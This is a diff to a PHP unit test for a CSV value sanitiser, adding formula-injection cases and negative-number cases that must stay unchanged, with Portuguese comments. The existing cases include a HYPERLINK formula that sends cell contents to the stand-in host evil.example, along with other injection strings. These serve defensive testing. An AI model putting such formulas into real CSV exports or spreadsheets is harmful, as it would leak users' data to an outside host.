@@ -29,6 +29,8 @@ class CsvValueTest extends TestCase
             'hyperlink exfiltration' => ['=HYPERLINK("http://evil.example/?d="&A1,"clique")'],
             'plus' => ['+1+1'],
             'minus' => ['-1+1'],
+            'minus then cell ref' => ['-A1'],
+            'minus number then text' => ['-5000,00 ;=1+1'],
             'at sign' => ['@SUM(A1:A9)'],
             'tab' => ["\t=1+1"],
             'carriage return' => ["\r=1+1"],
@@ -72,6 +74,12 @@ class CsvValueTest extends TestCase
             'float' => [180000.5, '180000.5'],
             'empty string' => ['', ''],
             'null stays null' => [null, null],
+            // Um número negativo puro não é fórmula (LF-100244): sem plica,
+            // continua a ser um número na folha de cálculo.
+            'negative pt decimal' => ['-5000,00', '-5000,00'],
+            'negative percentage' => ['-2,13', '-2,13'],
+            'negative dot decimal' => ['-2.13', '-2.13'],
+            'negative float' => [-5000.5, '-5000.5'],
             // Um `=` no MEIO não é fórmula nenhuma.
             'equals inside' => ['a=b', 'a=b'],
         ];
